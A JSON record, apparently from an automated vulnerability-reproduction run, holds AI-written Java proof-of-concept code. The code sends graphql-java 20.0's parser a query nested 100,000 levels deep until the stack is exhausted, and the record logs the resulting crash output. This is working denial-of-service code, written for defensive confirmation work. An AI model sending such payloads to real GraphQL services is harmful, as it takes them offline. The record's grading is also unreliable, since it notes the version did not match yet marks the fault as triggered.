@@ -1,0 +1,57 @@
+{
+ "eid": "seatunnel-graphql-java-20.0",
+ "component": "com.graphql-java:graphql-java",
+ "version": "20.0",
+ "fixed": "20.1",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "seatunnel-graphql-java-20.0",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 12937,
+    "completion_tokens_details": {
+     "reasoning_tokens": 11948,
+     "text_tokens": 988
+    },
+    "prompt_tokens": 2161,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 2161
+    },
+    "total_tokens": 15098
+   },
+   "finish_reason": "stop",
+   "elapsed": 73.8,
+   "plan": {
+    "surface": "graphql.parser.Parser.parseDocument (the parse entry point used by GraphQLUtil.validateSinkOperation)",
+    "files": [
+     {
+      "path": "Repro.java",
+      "content": "import graphql.GraphQL;\nimport graphql.language.Document;\nimport graphql.parser.Parser;\n\npublic class Repro {\n    static String libVersion() {\n        String v = null;\n        try {\n            java.lang.reflect.Field f = GraphQL.class.getField(\"VERSION\");\n            Object o = f.get(null);\n            if (o != null) v = String.valueOf(o);\n        } catch (Throwable ignored) {}\n        if (v == null || v.isEmpty()) {\n            try { v = GraphQL.class.getPackage().getImplementationVersion(); } catch (Throwable ignored) {}\n        }\n        if (v == null || v.isEmpty()) {\n            try {\n                java.security.CodeSource cs = GraphQL.class.getProtectionDomain().getCodeSource();\n                if (cs != null && cs.getLocation() != null) {\n                    java.io.File file = new java.io.File(cs.getLocation().toURI());\n                    try (java.util.jar.JarFile jf = new java.util.jar.JarFile(file)) {\n                        java.util.jar.Manifest mf = jf.getManifest();\n                        if (mf != null) v = mf.getMainAttributes().getValue(\"Implementation-Version\");\n                    }\n                }\n            } catch (Throwable ignored) {}\n        }\n        return (v == null || v.isEmpty()) ? \"UNKNOWN\" : v;\n    }\n\n    static String deepQuery(int depth) {\n        StringBuilder sb = new StringBuilder(depth * 5 + 16);\n        sb.append(\"query {\");\n        for (int i = 0; i < depth; i++) sb.append(\" f {\");\n        sb.append(\" id \");\n        for (int i = 0; i < depth; i++) sb.append('}');\n        sb.append('}');\n        return sb.toString();\n    }\n\n    public static void main(String[] args) throws Exception {\n        System.out.println(\"LIBVERSION=\" + libVersion());\n        final int depth = 100000;\n        final String query = deepQuery(depth);\n        System.out.println(\"QUERY_LENGTH=\" + query.length());\n        System.out.println(\"NESTING_DEPTH=\" + depth);\n\n        final String[] outcome = new String[1];\n        Thread t = new Thread(() -> {\n            try {\n                Document doc = new Parser().parseDocument(query);\n                outcome[0] = (doc == null) ? \"NULL_DOCUMENT\" : \"PARSED\";\n            } catch (StackOverflowError e) {\n                outcome[0] = \"STACK_OVERFLOW\";\n            } catch (Throwable e) {\n                outcome[0] = \"ERROR:\" + e.getClass().getName();\n            }\n        });\n        t.start();\n        t.join();\n\n        System.out.println(\"PARSE_OUTCOME=\" + outcome[0]);\n        if (\"STACK_OVERFLOW\".equals(outcome[0])) {\n            System.out.println(\"RESULT=STACK_EXHAUSTED\");\n        } else if (\"PARSED\".equals(outcome[0])) {\n            System.out.println(\"RESULT=NO_FAULT\");\n        } else {\n            System.out.println(\"RESULT=NO_FAULT\");\n        }\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "Repro"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "A deeply nested GraphQL selection set drives graphql-java 20.0's recursive parser until it throws StackOverflowError."
+    },
+    "rationale": "The downstream GraphQL connector validates the user-supplied query string with GraphQLUtil.validateSinkOperation, which reaches graphql-java's parser. The reproduction feeds a syntactically valid query with 100000 nested selection sets directly to graphql.parser.Parser.parseDocument and reports STACK_EXHAUSTED only when a StackOverflowError is actually observed. Library version is read from graphql.GraphQL at runtime."
+   },
+   "rc": 0,
+   "elapsed_run": 0.77,
+   "stdout": "LIBVERSION=UNKNOWN\r\nQUERY_LENGTH=500012\r\nNESTING_DEPTH=100000\r\nPARSE_OUTCOME=STACK_OVERFLOW\r\nRESULT=STACK_EXHAUSTED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "STACK_EXHAUSTED",
+   "why": "LIBVERSION=UNKNOWN does not match 20.0"
+  }
+ ],
+ "token": "STACK_EXHAUSTED",
+ "attempt_used": 1,
+ "wall_s": 74.6
+}
